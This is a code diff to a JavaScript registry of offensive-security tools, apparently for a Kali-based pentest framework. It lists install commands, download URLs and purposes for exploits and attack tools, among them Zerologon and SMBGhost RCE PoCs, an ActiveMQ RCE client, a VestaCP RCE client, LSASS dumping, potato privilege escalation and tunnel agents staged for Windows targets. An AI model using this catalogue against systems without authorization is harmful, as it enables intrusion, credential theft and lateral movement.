@@ -74,7 +74,7 @@
    ['getnpusers', 'AD'], ['getuserspns', 'AD'], ['getst', 'AD'], ['gettgt', 'AD'], ['ticketer', 'AD'],
    ['addcomputer', 'AD'], ['rbcd', 'AD'], ['dacledit', 'AD'], ['lookupsid', 'AD'], ['raisechild', 'AD'],
    ['goldenpac', 'AD'], ['smbserver', 'Support'], ['dpapi', 'Credentials'],
-   ['smbexec', 'Lateral'], ['changepasswd', 'AD'], ['get-gpppassword', 'Credentials'], ['owneredit', 'AD']].forEach(function (row) {
+   ['smbexec', 'Lateral'], ['changepasswd', 'AD'], ['get-gpppassword', 'Credentials'], ['owneredit', 'AD'], ['smbclient', 'AD']].forEach(function (row) {
     var t = row[0], k = 'impacket-' + t, real = IMP_CASE[t] || t;   // real = the Kali wrapper / script case
     A[k] = { key: k, label: k, category: row[1], os: 'linux', class: 'kali', on_kali: true, install: '',
       canonical: 'impacket-' + real,
@@ -116,6 +116,7 @@
     reclass(r[0], { class: 'apt', on_kali: false, install: 'sudo apt install -y ' + r[1], bins: [r[0]], source: 'kali/' + r[1] });
   });
   reclass('name-that-hash', { bins: ['name-that-hash', 'nth'], variants: ['name-that-hash', 'nth'] });
+  reclass('bloodhound-python', { bins: ['bloodhound-python', 'bloodhound-ce-python'], variants: ['bloodhound-python', 'bloodhound-ce-python'] });
   reclass('penelope', { purpose: 'shell handler, auto PTY upgrade, session management, logging + file transfer (catch your reverse shells here)' });
   // pipx (no Kali package)
   reclass('git-dumper', { class: 'pipx', on_kali: false, install: 'pipx install git-dumper', bins: ['git-dumper'], source: 'arthaud/git-dumper', license: 'MIT' });
@@ -133,7 +134,7 @@
   reclass('mssqlclient.py', { canonical: 'impacket-mssqlclient', variants: ['impacket-mssqlclient', 'mssqlclient.py'] });  // alias of the impacket wrapper
   // BloodHound GUI: obol does the analysis on-site and never invokes the GUI, but offer it if the box lacks
   // it. have-guarded, so it only installs (and pulls neo4j) when actually absent.
-  reclass('bloodhound', { class: 'apt', on_kali: false, install: 'sudo apt install -y bloodhound', bins: ['bloodhound'], source: 'kali/bloodhound', purpose: 'BloodHound GUI (optional, obol analyses collection data on-site)' });
+  reclass('bloodhound', { class: 'apt', on_kali: false, install: 'sudo apt install -y bloodhound', bins: ['bloodhound', 'bloodhound-cli'], variants: ['bloodhound', 'bloodhound-cli'], source: 'kali/bloodhound', purpose: 'BloodHound GUI (optional, obol analyses collection data on-site)' });
   // ysoserial: Java deserialization payload generator used by the web lane (java -jar ysoserial.jar).
   // One jar, Java already present - fetch + cache it like any other material.
   reclass('ysoserial', { class: 'material', on_kali: false, gh_repo: 'frohoff/ysoserial', gh_asset: 'ysoserial.*\\.jar$', dest: 'ysoserial.jar', bins: ['ysoserial.jar'], canonical: 'ysoserial', source: 'frohoff/ysoserial', license: 'MIT', purpose: 'Java deserialization payload generator (gadget chains)' });
@@ -165,9 +166,9 @@
       canonical: 'pygpoabuse', variants: ['pygpoabuse', 'pygpoabuse.py'],
       source: 'Hackndo/pyGPOAbuse', license: 'MIT', purpose: 'GPO edit-rights -> scheduled task' },
     { key: 'zerologon-scan', label: 'zerologon (tester)', category: 'AD', os: 'linux', class: 'git',
-      install: 'git clone https://github.com/SecuraBV/CVE-2020-1472 ~/tools/CVE-2020-1472',
+      install: 'git clone https://github.com/bvcyber/CVE-2020-1472 ~/tools/CVE-2020-1472',
       canonical: 'zerologon-scan', variants: ['zerologon-scan', 'zerologon_tester.py'],
-      source: 'SecuraBV/CVE-2020-1472', license: 'MIT', purpose: 'safe Zerologon vulnerability check' },
+      source: 'bvcyber/CVE-2020-1472', license: 'MIT', purpose: 'safe Zerologon vulnerability check' },
     // APT tools
     { key: 'odat', label: 'odat', category: 'Database', os: 'linux', class: 'apt',
       install: 'sudo apt install -y odat', bins: ['odat'], canonical: 'odat', variants: ['odat'],
@@ -182,8 +183,11 @@
       install: 'sudo apt install -y mdbtools', bins: ['mdb-sql'], canonical: 'mdb-sql', variants: ['mdb-sql'],
       source: 'kali/mdbtools', license: 'LGPL-2.0', purpose: 'Microsoft Access (.mdb) table and data extractor' },
     { key: 'cisco-decrypt', label: 'cisco-decrypt', category: 'Cracking', os: 'linux', class: 'apt',
-      install: 'sudo apt install -y cisco-decrypt', bins: ['cisco-decrypt'], canonical: 'cisco-decrypt', variants: ['cisco-decrypt'],
-      source: 'kali/cisco-decrypt', license: 'GPL-2.0', purpose: 'Decrypt Cisco Type 7 passwords' },
+      install: 'sudo apt install -y vpnc', bins: ['cisco-decrypt'], canonical: 'cisco-decrypt', variants: ['cisco-decrypt'],
+      source: 'kali/vpnc', license: 'GPL-2.0', purpose: 'Decrypt Cisco Type 7 passwords' },
+    { key: 'fcrackzip', label: 'fcrackzip', category: 'Cracking', os: 'linux', class: 'apt',
+      install: 'sudo apt install -y fcrackzip', bins: ['fcrackzip'], canonical: 'fcrackzip', variants: ['fcrackzip'],
+      source: 'kali/fcrackzip', license: 'GPL-2.0', purpose: 'Fast dictionary and brute-force recovery for encrypted ZIP archives' },
     { key: 'cewl', label: 'cewl', category: 'Cracking', os: 'linux', class: 'apt',
       install: 'sudo apt install -y cewl', bins: ['cewl'], canonical: 'cewl', variants: ['cewl'],
       source: 'kali/cewl', license: 'GPL-2.0', purpose: 'Spider a website to generate a custom wordlist' },
@@ -210,7 +214,7 @@
       source: 'kali/faketime', license: 'GPL-2.0', purpose: 'Run a command with a forged system clock (bypass KRB_AP_ERR_SKEW)' },
     { key: 'rdate', label: 'rdate', category: 'Support', os: 'linux', class: 'apt',
       install: 'sudo apt install -y rdate', bins: ['rdate'], canonical: 'rdate', variants: ['rdate'],
-      source: 'kali/rdate', license: 'BSD', purpose: 'Sync local system clock against a remote host or DC' },
+      source: 'kali/rdate', license: 'BSD', purpose: 'Query remote host clock read-only (rdate -n -p) to compute faketime skew offset' },
     { key: 'dos2unix', label: 'dos2unix', category: 'Support', os: 'linux', class: 'apt',
       install: 'sudo apt install -y dos2unix', bins: ['dos2unix'], canonical: 'dos2unix', variants: ['dos2unix'],
       source: 'kali/dos2unix', license: 'FreeBSD', purpose: 'Strip Windows CRLF line endings from shell and exploit scripts' },
@@ -239,11 +243,11 @@
       install: 'sudo apt install -y tftp-hpa', bins: ['tftp'], canonical: 'tftp', variants: ['tftp'],
       source: 'kali/tftp-hpa', license: 'BSD', purpose: 'UDP Trivial File Transfer Protocol client' },
     { key: 'rlogin', label: 'rlogin', category: 'Recon', os: 'linux', class: 'apt',
-      install: 'sudo apt install -y rsh-client', bins: ['rlogin'], canonical: 'rlogin', variants: ['rlogin'],
-      source: 'kali/rsh-client', license: 'BSD', purpose: 'Legacy Berkeley r-services remote login client' },
+      install: 'sudo apt install -y rsh-redone-client', bins: ['rlogin', 'rsh-redone-rlogin'], canonical: 'rlogin', variants: ['rlogin', 'rsh-redone-rlogin'],
+      source: 'kali/rsh-redone-client', license: 'BSD', purpose: 'Legacy Berkeley r-services remote login client' },
     { key: 'rsh', label: 'rsh', category: 'Recon', os: 'linux', class: 'apt',
-      install: 'sudo apt install -y rsh-client', bins: ['rsh'], canonical: 'rsh', variants: ['rsh'],
-      source: 'kali/rsh-client', license: 'BSD', purpose: 'Legacy Berkeley r-services remote login client' },
+      install: 'sudo apt install -y rsh-redone-client', bins: ['rsh', 'rsh-redone-rsh'], canonical: 'rsh', variants: ['rsh', 'rsh-redone-rsh'],
+      source: 'kali/rsh-redone-client', license: 'BSD', purpose: 'Legacy Berkeley r-services remote login client' },
     { key: 'rwho', label: 'rwho', category: 'Recon', os: 'linux', class: 'apt',
       install: 'sudo apt install -y rwho', bins: ['rwho'], canonical: 'rwho', variants: ['rwho'],
       source: 'kali/rwho', license: 'BSD', purpose: 'List logged-in users announced over legacy rwho broadcasts' },
@@ -277,17 +281,23 @@
     { key: 'snmpbulkwalk', label: 'snmpbulkwalk', category: 'Recon', os: 'linux', class: 'apt',
       install: 'sudo apt install -y snmp', bins: ['snmpbulkwalk'], canonical: 'snmpbulkwalk', variants: ['snmpbulkwalk'],
       source: 'kali/snmp', license: 'BSD', purpose: 'Fast bulk walk of SNMP MIB trees' },
+    { key: 'snmpset', label: 'snmpset', category: 'Recon', os: 'linux', class: 'apt',
+      install: 'sudo apt install -y snmp', bins: ['snmpset'], canonical: 'snmpset', variants: ['snmpset'],
+      source: 'kali/snmp', license: 'BSD', purpose: 'Write SNMP MIB variables over RW community strings (numeric OIDs work out of the box on stock Kali; pair with snmp-mibs-downloader for named MIB OIDs)' },
+    { key: 'snmp-mibs-downloader', label: 'snmp-mibs-downloader', category: 'Recon', os: 'linux', class: 'apt',
+      install: 'sudo apt install -y snmp-mibs-downloader', bins: ['/usr/share/snmp/mibs/ietf/SNMPv2-MIB'], canonical: 'snmp-mibs-downloader', variants: ['/usr/share/snmp/mibs/ietf/SNMPv2-MIB', '/var/lib/mibs/ietf/SNMPv2-MIB', 'download-mibs'],
+      source: 'kali/snmp-mibs-downloader', license: 'BSD', purpose: 'Optional IETF SNMP MIB files so snmpwalk/snmpset translate numeric OIDs into readable names' },
     { key: 'kdestroy', label: 'kdestroy', category: 'AD', os: 'linux', class: 'apt',
       install: 'sudo apt install -y krb5-user', bins: ['kdestroy'], canonical: 'kdestroy', variants: ['kdestroy'],
       source: 'kali/krb5-user', license: 'MIT', purpose: 'Purge cached Kerberos tickets from the active ccache' },
     { key: 'pykeepass', label: 'pykeepass', category: 'Credentials', os: 'linux', class: 'apt',
-      install: 'sudo apt install -y python3-pykeepass', bins: ['pykeepass'], canonical: 'pykeepass', variants: ['pykeepass'],
+      install: 'sudo apt install -y python3-pykeepass', py_mods: ['pykeepass'], bins: ['pykeepass'], canonical: 'pykeepass', variants: ['pykeepass'],
       source: 'kali/python3-pykeepass', license: 'GPL-3.0', purpose: 'Python library for reading KeePass .kdbx databases' },
     { key: 'pymongo', label: 'python3-pymongo', category: 'Database', os: 'linux', class: 'apt',
-      install: 'sudo apt install -y python3-pymongo', bins: ['pymongo'], canonical: 'pymongo', variants: ['pymongo'],
+      install: 'sudo apt install -y python3-pymongo', py_mods: ['pymongo'], bins: ['pymongo'], canonical: 'pymongo', variants: ['pymongo'],
       source: 'kali/python3-pymongo', license: 'Apache-2.0', purpose: 'Python MongoDB client driver used by mongo-enum one-liners' },
     { key: 'pyjwt', label: 'python3-jwt', category: 'Web', os: 'linux', class: 'apt',
-      install: 'sudo apt install -y python3-jwt', bins: ['jwt'], canonical: 'jwt', variants: ['jwt'],
+      install: 'sudo apt install -y python3-jwt', py_mods: ['jwt'], bins: ['jwt'], canonical: 'jwt', variants: ['jwt'],
       source: 'kali/python3-jwt', license: 'MIT', purpose: 'Python JWT library (import jwt) for forging HS256/none/confusion tokens' },
     { key: 'mingw-w64', label: 'mingw-w64', category: 'Exploitation', os: 'linux', class: 'apt',
       install: 'sudo apt install -y mingw-w64', bins: ['x86_64-w64-mingw32-gcc', 'i686-w64-mingw32-gcc'], canonical: 'x86_64-w64-mingw32-gcc', variants: ['x86_64-w64-mingw32-gcc', 'i686-w64-mingw32-gcc'],
@@ -299,7 +309,7 @@
       install: 'sudo apt install -y python3-fissix', bins: ['2to3'], canonical: '2to3', variants: ['2to3'],
       source: 'kali/python3-fissix', license: 'PSF-2.0', purpose: 'Convert legacy Python 2 Exploit-DB scripts to Python 3 (fissix lib2to3 backport)' },
     { key: 'python3-venv', label: 'python3-venv', category: 'Support', os: 'linux', class: 'apt',
-      install: 'sudo apt install -y python3-venv', bins: ['ensurepip'], canonical: 'ensurepip', variants: ['ensurepip'],
+      install: 'sudo apt install -y python3-venv', py_mods: ['venv', 'ensurepip'], bins: ['ensurepip'], canonical: 'ensurepip', variants: ['ensurepip'],
       source: 'kali/python3-venv', license: 'PSF-2.0', purpose: 'Python virtual environment support (python3 -m venv) for isolated exploit deps' },
     { key: 'mono-utils', label: 'monodis (.NET)', category: 'Windows privesc', os: 'linux', class: 'apt',
       install: 'sudo apt install -y mono-utils', bins: ['monodis'], canonical: 'monodis', variants: ['monodis', 'ilspycmd'],
@@ -314,10 +324,34 @@
       install: 'sudo apt install -y jq', bins: ['jq'], canonical: 'jq', variants: ['jq'],
       source: 'kali/jq', license: 'MIT', purpose: 'Filter and extract fields from JSON API responses and spider dumps' },
     { key: 'subl', label: 'Sublime Text (subl)', category: 'Support', os: 'linux', class: 'apt',
-      install: 'sudo install -d -m 0755 /etc/apt/keyrings && wget -qO - https://download.sublimetext.com/sublimehq-pub.gpg | sudo tee /etc/apt/keyrings/sublimehq-pub.asc > /dev/null && printf \'Types: deb\\nURIs: https://download.sublimetext.com/\\nSuites: apt/stable/\\nSigned-By: /etc/apt/keyrings/sublimehq-pub.asc\\n\' | sudo tee /etc/apt/sources.list.d/sublime-text.sources > /dev/null && sudo apt update && sudo apt install -y sublime-text',
+      install: 'sudo install -d -m 0755 /etc/apt/keyrings && curl -fsSL https://download.sublimetext.com/sublimehq-pub.gpg | gpg --dearmor | sudo tee /etc/apt/keyrings/sublimehq-pub.gpg > /dev/null && printf \'Types: deb\\nURIs: https://download.sublimetext.com/\\nSuites: apt/stable/\\nSigned-By: /etc/apt/keyrings/sublimehq-pub.gpg\\n\' | sudo tee /etc/apt/sources.list.d/sublime-text.sources > /dev/null && sudo apt update && sudo apt install -y sublime-text',
       bins: ['subl'], canonical: 'subl', variants: ['subl', 'sublime-text', '/opt/sublime_text/sublime_text'],
       source: 'sublimehq/sublime-text', license: 'Proprietary', purpose: 'Fast GUI text and code editor (subl) for multi-file exploit editing and engagement notes' },
+    { key: 'libssl-dev', label: 'libssl-dev', category: 'Support', os: 'linux', class: 'apt',
+      install: 'sudo apt install -y libssl-dev', bins: ['/usr/include/openssl/ssl.h'], canonical: 'libssl-dev', variants: ['/usr/include/openssl/ssl.h', '/usr/include/x86_64-linux-gnu/openssl/opensslconf.h'],
+      source: 'kali/libssl-dev', license: 'Apache-2.0', purpose: 'OpenSSL C development headers for building Python C-extension wheels' },
+    { key: 'python3-dev', label: 'python3-dev', category: 'Support', os: 'linux', class: 'apt',
+      install: 'sudo apt install -y python3-dev', bins: ['python3-config'], canonical: 'python3-config', variants: ['python3-config'],
+      source: 'kali/python3-dev', license: 'PSF-2.0', purpose: 'CPython C-extension headers (Python.h) for compiling native wheels such as aerospike' },
+    { key: 'zlib1g-dev', label: 'zlib1g-dev', category: 'Support', os: 'linux', class: 'apt',
+      install: 'sudo apt install -y zlib1g-dev', bins: ['/usr/include/zlib.h'], canonical: 'zlib1g-dev', variants: ['/usr/include/zlib.h'],
+      source: 'kali/zlib1g-dev', license: 'Zlib', purpose: 'zlib C compression headers required by native Python and C builds' },
+    { key: 'build-essential', label: 'build-essential', category: 'Exploitation', os: 'linux', class: 'apt',
+      install: 'sudo apt install -y build-essential', bins: ['make', 'g++'], canonical: 'make', variants: ['make', 'g++'],
+      source: 'kali/build-essential', license: 'GPL-3.0', purpose: 'Standard GNU C/C++ compiler toolchain and make' },
+    { key: 'mono-mcs', label: 'mono-mcs (.NET compiler)', category: 'Windows privesc', os: 'linux', class: 'apt',
+      install: 'sudo apt install -y mono-mcs mono-devel', bins: ['mcs'], canonical: 'mcs', variants: ['mcs', 'mono-csc'],
+      source: 'kali/mono-mcs', license: 'MIT', purpose: 'Compile C# (.cs) Windows services and exploits into .NET .exe/.dll assemblies on Kali' },
+    { key: 'javac', label: 'javac (JDK)', category: 'Exploitation', os: 'linux', class: 'apt',
+      install: 'sudo apt install -y default-jdk-headless', bins: ['javac'], canonical: 'javac', variants: ['javac', 'jar'],
+      source: 'kali/default-jdk-headless', license: 'GPL-2.0', purpose: 'Java compiler (javac) and JAR builder for compiling Java exploits and plugins' },
+    { key: 'jdb', label: 'jdb (Java Debugger)', category: 'Exploitation', os: 'linux', class: 'apt',
+      install: 'sudo apt install -y default-jdk-headless', bins: ['jdb'], canonical: 'jdb', variants: ['jdb'],
+      source: 'kali/default-jdk-headless', license: 'GPL-2.0', purpose: 'Attach to Java Debug Wire Protocol (JDWP) sockets and evaluate expressions' },
     // PIPX tools
+    { key: 'uv', label: 'uv', category: 'Support', os: 'linux', class: 'pipx',
+      install: 'pipx install uv', bins: ['uv'], canonical: 'uv', variants: ['uv'],
+      source: 'astral-sh/uv', license: 'Apache-2.0', purpose: 'Fast Python version and virtual-environment manager for side-by-side Python 3.12 runtimes' },
     { key: 'olevba', label: 'olevba', category: 'Support', os: 'linux', class: 'pipx',
       install: 'pipx install oletools', bins: ['olevba'], canonical: 'olevba', variants: ['olevba'],
       source: 'decalage2/oletools', license: 'BSD-2-Clause', purpose: 'Extract and analyze VBA macros from Office documents' },
@@ -332,8 +366,8 @@
       install: 'git clone https://github.com/dirkjanm/krbrelayx ~/tools/krbrelayx', canonical: 'dnstool.py', variants: ['dnstool.py', 'dnstool'],
       source: 'dirkjanm/krbrelayx', license: 'MIT', purpose: 'Manipulate Active Directory Integrated DNS (ADIDNS) records over LDAP' },
     { key: 'timeroast', label: 'timeroast', category: 'AD', os: 'linux', class: 'git',
-      install: 'git clone https://github.com/SecuraBV/Timeroast ~/tools/Timeroast', canonical: 'timeroast.py', variants: ['timeroast.py', 'timeroast'],
-      source: 'SecuraBV/Timeroast', license: 'GPL-2.0', purpose: 'Unauthenticated NTP MS-SNTP computer account hash roasting' },
+      install: 'git clone https://github.com/bvcyber/Timeroast ~/tools/Timeroast', canonical: 'timeroast.py', variants: ['timeroast.py', 'timeroast'],
+      source: 'bvcyber/Timeroast', license: 'GPL-2.0', purpose: 'Unauthenticated NTP MS-SNTP computer account hash roasting' },
     { key: 'vncpwd', label: 'vncpwd', category: 'Cracking', os: 'linux', class: 'git',
       install: 'git clone https://github.com/trinitronx/vncpasswd.py ~/tools/vncpasswd.py', canonical: 'vncpasswd.py', variants: ['vncpwd', 'vncpasswd.py', 'vncpasswd'],
       source: 'trinitronx/vncpasswd.py', license: 'GPL-2.0', purpose: 'Decrypt static DES-encrypted VNC password files and hex blobs' },
@@ -350,8 +384,8 @@
       install: 'git clone https://github.com/matro7sh/keepass-dump-masterkey ~/tools/keepass-dump-masterkey', canonical: 'keepass_dump_masterkey.py', variants: ['keepass_dump_masterkey.py', 'keepass-dump-masterkey', 'poc.py'],
       source: 'matro7sh/keepass-dump-masterkey', license: 'MIT', purpose: 'CVE-2023-32784 KeePass 2.x memory dump master-password recovery' },
     { key: 'smbghost-scanner', label: 'scanner.py (SMBGhost)', category: 'Recon', os: 'linux', class: 'git',
-      install: 'git clone https://github.com/ollypwn/SMBGhost ~/tools/SMBGhost', canonical: 'scanner.py', variants: ['smbghost-scanner', 'scanner.py'],
-      source: 'ollypwn/SMBGhost', license: 'MIT', purpose: 'CVE-2020-0796 SMBv3 compression vulnerability scanner' },
+      install: 'git clone https://github.com/ly4k/SMBGhost ~/tools/SMBGhost', canonical: 'scanner.py', variants: ['smbghost-scanner', 'scanner.py'],
+      source: 'ly4k/SMBGhost', license: 'MIT', purpose: 'CVE-2020-0796 SMBv3 compression vulnerability scanner' },
     { key: 'smbghost-rce', label: 'SMBGhost_RCE.py', category: 'Exploitation', os: 'linux', class: 'git',
       install: 'git clone https://github.com/chompie1337/SMBGhost_RCE_PoC ~/tools/SMBGhost_RCE_PoC', canonical: 'SMBGhost_RCE.py', variants: ['SMBGhost_RCE.py', 'smbghost_rce.py', 'smbghost-rce'],
       source: 'chompie1337/SMBGhost_RCE_PoC', license: 'MIT', purpose: 'CVE-2020-0796 SMBv3 compression remote code execution PoC' },
@@ -370,7 +404,22 @@
     { key: 'activemq-cve-2023-46604', label: 'activemq_cve_2023_46604.py', category: 'Web', os: 'linux', class: 'shim',
       install: 'installed by download-loadout.sh -> ~/.local/bin/activemq_cve_2023_46604.py', bins: ['activemq_cve_2023_46604.py'], canonical: 'activemq_cve_2023_46604.py', variants: ['activemq_cve_2023_46604.py'],
       source: 'obol/python3-stdlib-shim', license: 'AGPL-3.0', purpose: 'Apache ActiveMQ OpenWire ClassPathXmlApplicationContext RCE client (CVE-2023-46604)' },
+    { key: 'jdwp-shellifier', label: 'jdwp_shellifier.py', category: 'Exploitation', os: 'linux', class: 'shim',
+      install: 'installed by download-loadout.sh -> ~/.local/bin/jdwp_shellifier.py', bins: ['jdwp_shellifier.py', 'jdwp-shellifier.py'], canonical: 'jdwp_shellifier.py', variants: ['jdwp_shellifier.py', 'jdwp-shellifier.py', 'jdwp-shellifier'],
+      source: 'obol/python3-stdlib-shim', license: 'AGPL-3.0', purpose: 'Python 3 JDWP debugger protocol client for evaluating expressions over forwarded debug sockets' },
+    { key: 'obol-py312', label: 'obol-py312', category: 'Support', os: 'linux', class: 'shim',
+      install: 'installed by download-loadout.sh -> ~/.local/bin/obol-py312', bins: ['obol-py312'], canonical: 'obol-py312', variants: ['obol-py312'],
+      source: 'obol/py312-compat-venv', license: 'AGPL-3.0', purpose: 'Python 3.12 compatibility venv wrapper preloaded with aerospike, jpype1, jaydebeapi, legacy-cgi, standard-telnetlib, and patched oscrypto' },
+    { key: 'obol-panel-check', label: 'obol-panel-check', category: 'Web', os: 'linux', class: 'shim',
+      install: 'installed by download-loadout.sh -> ~/.local/bin/obol-panel-check', bins: ['obol-panel-check'], canonical: 'obol-panel-check', variants: ['obol-panel-check'],
+      source: 'obol/python3-stdlib-shim', license: 'AGPL-3.0', purpose: 'Multi-panel (VestaCP/Usermin/Webmin) plus SSH/FTP reachability and bounded single-pass credential checker' },
+    { key: 'obol-vesta-rce', label: 'obol-vesta-rce', category: 'Web', os: 'linux', class: 'shim',
+      install: 'installed by download-loadout.sh -> ~/.local/bin/obol-vesta-rce', bins: ['obol-vesta-rce'], canonical: 'obol-vesta-rce', variants: ['obol-vesta-rce'],
+      source: 'obol/python3-stdlib-shim', license: 'AGPL-3.0', purpose: 'Offline Python 3 stdlib VestaCP authenticated RCE client supporting v1 JSON/form and classic HTML forms' },
     // Release binary / material
+    { key: 'h2-jar', label: 'h2.jar (JDBC)', category: 'Database', os: 'linux', class: 'material',
+      url: 'https://repo1.maven.org/maven2/com/h2database/h2/2.2.224/h2-2.2.224.jar', dest: 'h2.jar', bins: ['h2.jar'], canonical: 'h2.jar', variants: ['h2.jar'],
+      source: 'com.h2database/h2', license: 'MPL-2.0', purpose: 'H2 database JDBC driver JAR for jaydebeapi / Java JDBC connections from Kali' },
     { key: 'rmg', label: 'rmg', category: 'Web', os: 'linux', class: 'material',
       gh_repo: 'qtc-de/remote-method-guesser', gh_asset: 'rmg-.*\\.jar$', dest: 'rmg.jar', bins: ['rmg', 'rmg.jar'], canonical: 'rmg', variants: ['rmg', 'rmg.jar'],
       source: 'qtc-de/remote-method-guesser', license: 'MIT', purpose: 'Java RMI registry, Activator, and DGC enumeration and deserialization scanner' },
@@ -425,6 +474,8 @@
     // Windows enum / privesc / AD (fetched to Kali, staged into www/ to serve to a Windows target)
     { key: 'winpeas', label: 'winPEAS (x64)', category: 'Windows enum', os: 'windows', class: 'stage-win',
       url: PEASS + '/winPEASx64.exe', dest: 'winPEASx64.exe', bins: ['winPEASx64.exe'], source: 'peass-ng/PEASS-ng', license: 'GPL-3.0', purpose: 'Windows privesc enumeration', av_note: AV },
+    { key: 'winpeas-any', label: 'winPEAS (AnyCPU)', category: 'Windows enum', os: 'windows', class: 'stage-win',
+      url: PEASS + '/winPEASany.exe', dest: 'winPEASany.exe', bins: ['winPEASany.exe'], source: 'peass-ng/PEASS-ng', license: 'GPL-3.0', purpose: 'Architecture-independent .NET winPEAS binary (x86/x64)', av_note: AV },
     { key: 'seatbelt', label: 'Seatbelt', category: 'Windows enum', os: 'windows', class: 'stage-win',
       url: 'https://github.com/r3motecontrol/Ghostpack-CompiledBinaries/raw/master/Seatbelt.exe', dest: 'Seatbelt.exe', bins: ['Seatbelt.exe'], source: 'GhostPack/Seatbelt', license: 'BSD-3-Clause', purpose: 'host security-posture enum (.NET)', av_note: AV },
     { key: 'powerview', label: 'PowerView', category: 'Windows enum', os: 'windows', class: 'stage-win',
@@ -432,7 +483,7 @@
     { key: 'procdump', label: 'ProcDump', category: 'Windows privesc', os: 'windows', class: 'stage-win',
       url: 'https://download.sysinternals.com/files/Procdump.zip', extract_member: 'procdump64\\.exe$', dest: 'procdump64.exe', bins: ['procdump64.exe', 'procdump.exe'], source: 'Sysinternals', license: 'Sysinternals EULA', purpose: 'LSASS minidump (signed MS binary)' },
     { key: 'godpotato', label: 'GodPotato', category: 'Windows privesc', os: 'windows', class: 'stage-win',
-      url: 'https://github.com/BeichenDream/GodPotato/releases/latest/download/GodPotato-NET4.exe', dest: 'GodPotato-NET4.exe', bins: ['GodPotato-NET4.exe'], source: 'BeichenDream/GodPotato', license: 'MIT', purpose: 'SeImpersonate -> SYSTEM (modern Windows)', av_note: AV },
+      url: 'https://github.com/BeichenDream/GodPotato/releases/latest/download/GodPotato-NET4.exe', dest: 'GodPotato-NET4.exe', bins: ['GodPotato-NET4.exe', 'GodPotato.exe'], source: 'BeichenDream/GodPotato', license: 'MIT', purpose: 'SeImpersonate -> SYSTEM (modern Windows)', av_note: AV },
     { key: 'winpeas-bat', label: 'winPEAS (.bat)', category: 'Windows enum', os: 'windows', class: 'stage-win',
       url: PEASS + '/winPEAS.bat', dest: 'winPEAS.bat', bins: ['winPEAS.bat'], source: 'peass-ng/PEASS-ng', license: 'GPL-3.0', purpose: 'winPEAS for constrained shells', av_note: AV },
     { key: 'rubeus', label: 'Rubeus', category: 'AD', os: 'windows', class: 'stage-win',
@@ -442,7 +493,9 @@
     { key: 'pypykatz', label: 'pypykatz', category: 'Credentials', os: 'linux', class: 'pipx', on_kali: true,
       install: 'pipx install pypykatz', dest: '', bins: ['pypykatz'], source: 'skelsec/pypykatz', license: 'MIT', purpose: 'pure-python LSASS/registry secrets parser' },
     { key: 'sharphound', label: 'SharpHound', category: 'AD', os: 'windows', class: 'stage-win',
-      gh_repo: 'BloodHoundAD/SharpHound', gh_asset: 'SharpHound.*\\.zip$', extract_member: 'SharpHound\\.exe$', dest: 'SharpHound.exe', bins: ['SharpHound.exe'], source: 'BloodHoundAD/SharpHound', license: 'GPL-3.0', purpose: 'BloodHound collection from a Windows foothold', av_note: AV },
+      gh_repo: 'SpecterOps/SharpHound', gh_asset: 'SharpHound.*\\.zip$', extract_member: 'SharpHound\\.exe$', dest: 'SharpHound.exe', bins: ['SharpHound.exe'], source: 'SpecterOps/SharpHound', license: 'GPL-3.0', purpose: 'BloodHound collection from a Windows foothold', av_note: AV },
+    { key: 'sharphound-ps1', label: 'SharpHound.ps1', category: 'AD', os: 'windows', class: 'stage-win',
+      url: 'https://raw.githubusercontent.com/SpecterOps/BloodHound-Legacy/master/Collectors/SharpHound.ps1', dest: 'SharpHound.ps1', bins: ['SharpHound.ps1'], source: 'SpecterOps/BloodHound-Legacy', license: 'GPL-3.0', purpose: 'PowerShell BloodHound collector for constrained or script-only footholds', av_note: AV },
     // SharpWSUS publishes NO GitHub releases (the release API 404s) - there is nothing to auto-fetch, so
     // flag it manual: the setup script skips it (no doomed download) and the Loadout card tells the operator
     // where to get it. Keeping the entry preserves the methodology/card for the WSUS lateral-movement lane.
@@ -462,9 +515,10 @@
     { key: 'chisel', label: 'chisel', category: 'Tunnel', os: 'multi', class: 'material',
       gh_repo: 'jpillora/chisel', gh_asset: 'chisel_.*_linux_amd64\\.gz$', dest: 'chisel', bins: ['chisel'], source: 'jpillora/chisel', license: 'MIT', purpose: 'reverse SOCKS / port-forward pivoting' },
     { key: 'ligolo-ng', label: 'ligolo-ng', category: 'Tunnel', os: 'multi', class: 'material',
-      gh_repo: 'nicocha30/ligolo-ng', gh_asset: 'ligolo-ng_proxy_.*linux_amd64.*\\.tar\\.gz$', extract_member: '(^|/)proxy$', dest: 'ligolo-proxy', bins: ['proxy', 'ligolo-proxy', 'ligolo-ng'], source: 'nicocha30/ligolo-ng', license: 'GPL-3.0', purpose: 'route-backed pivoting (proxy on Kali, agent on target)' },
+      install: 'sudo apt-get update && sudo apt-get install -y ligolo-ng || (mkdir -p ~/.local/bin ~/.obol/arsenal/www && curl -fsSL https://api.github.com/repos/nicocha30/ligolo-ng/releases/latest | grep -oE "https://[^\\\"]+ligolo-ng_(proxy_[^\\\"]+linux_amd64\\.tar\\.gz|agent_[^\\\"]+windows_amd64\\.zip|agent_[^\\\"]+linux_amd64\\.tar\\.gz)" | while read u; do case "$u" in *proxy*) curl -fsSL "$u" | tar -xz -C ~/.local/bin proxy && mv -f ~/.local/bin/proxy ~/.local/bin/ligolo-proxy ;; *windows*) curl -fsSL "$u" -o /tmp/lig-win.zip && unzip -qo /tmp/lig-win.zip agent.exe -d ~/.obol/arsenal/www/ ;; *agent*linux*) curl -fsSL "$u" | tar -xz -C ~/.obol/arsenal/www agent ;; esac; done)', gh_repo: 'nicocha30/ligolo-ng', gh_asset: 'ligolo-ng_proxy_.*linux_amd64.*\\.tar\\.gz$', extract_member: '(^|/)proxy$', dest: 'ligolo-proxy', bins: ['proxy', 'ligolo-proxy', 'ligolo-ng'], source: 'nicocha30/ligolo-ng', license: 'GPL-3.0', purpose: 'route-backed pivoting (proxy on Kali, agent on target)' },
     { key: 'ligolo-agent-win', label: 'ligolo-agent-win', category: 'Tunnel', os: 'windows', class: 'stage-win',
       gh_repo: 'nicocha30/ligolo-ng', gh_asset: 'ligolo-ng_agent_.*windows_amd64.*\\.zip$', extract_member: 'agent\\.exe$', dest: 'agent.exe', bins: ['agent.exe'], source: 'nicocha30/ligolo-ng', license: 'GPL-3.0', purpose: 'Ligolo-ng Windows target-side tunnel agent', av_note: AV },
